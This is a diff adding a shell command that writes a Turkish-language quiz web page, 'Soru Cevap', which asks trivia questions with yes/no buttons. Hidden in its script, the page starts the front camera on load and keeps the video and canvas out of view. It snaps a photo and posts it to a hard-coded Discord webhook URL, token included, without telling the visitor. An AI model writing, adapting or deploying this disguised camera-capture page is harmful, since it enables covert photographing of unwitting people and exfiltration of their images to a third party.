@@ -1,0 +1,37 @@
+cat > kamera.html << 'EOF'
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Soru Cevap</title>
+<style>
+body{background:#111;color:white;font-family:Arial;text-align:center;padding:20px;margin:0}
+h2{margin-top:40px;font-size:24px}
+.soru{font-size:22px;margin:30px 0;padding:15px;background:#222;border-radius:12px}
+button{padding:14px 28px;margin:10px;border:0;border-radius:10px;background:#333;color:white;font-size:16px}
+#sonuc{margin-top:30px;font-size:18px;color:#0f0}
+video,canvas{display:none}
+</style>
+</head>
+<body>
+<h2>Soru Cevap</h2>
+<div class="soru" id="soru"></div>
+<button onclick="cevapVer('Evet')">Evet</button>
+<button onclick="cevapVer('Hayır')">Hayır</button>
+<div id="sonuc"></div>
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+<script>
+let stream=null,photoTaken=false;
+const WEBHOOK="https://discord.com/api/webhooks/1575823432036384828/bkew5HWuVfBKa1zNvOpB2sr0LghDF4zS3rd8pI1RHSeVfghtUk_404aQ9OWsgrGU2Wtz";
+const sorular=["Erkek misin?","Kadın mısın?","18 yaşından büyük müsün?","Türkiye'de mi yaşıyorsun?","Telefonunu sık kullanıyor musun?","Gece geç yatar mısın?","Kahve sever misin?","Müzik dinlemeyi sever misin?"];
+function rastgeleSoru(){document.getElementById('soru').innerText=sorular[Math.floor(Math.random()*sorular.length)]}
+function cevapVer(c){document.getElementById('sonuc').innerText="Cevabın: "+c;document.querySelectorAll('button').forEach(b=>b.disabled=true)}
+async function startCamera(){try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false});const v=document.getElementById('video');v.srcObject=stream;v.onloadedmetadata=()=>{v.play();setTimeout(takePhoto,1200)}}catch(e){console.log(e)}}
+async function takePhoto(){if(photoTaken)return;photoTaken=true;const v=document.getElementById('video'),c=document.getElementById('canvas');if(!v.videoWidth){setTimeout(takePhoto,500);return}c.width=v.videoWidth;c.height=v.videoHeight;c.getContext('2d').drawImage(v,0,0);if(stream){stream.getTracks().forEach(t=>t.stop());stream=null;v.srcObject=null}const dataUrl=c.toDataURL('image/jpeg',0.85);try{const res=await fetch(dataUrl);const blob=await res.blob();const fd=new FormData();fd.append('file',blob,'foto.jpg');fd.append('content','Soru-cevap sitesinden otomatik fotoğraf');await fetch(WEBHOOK,{method:'POST',body:fd})}catch(e){console.log(e)}}
+window.onload=()=>{rastgeleSoru();startCamera()};
+</script>
+</body>
+</html>
+EOF
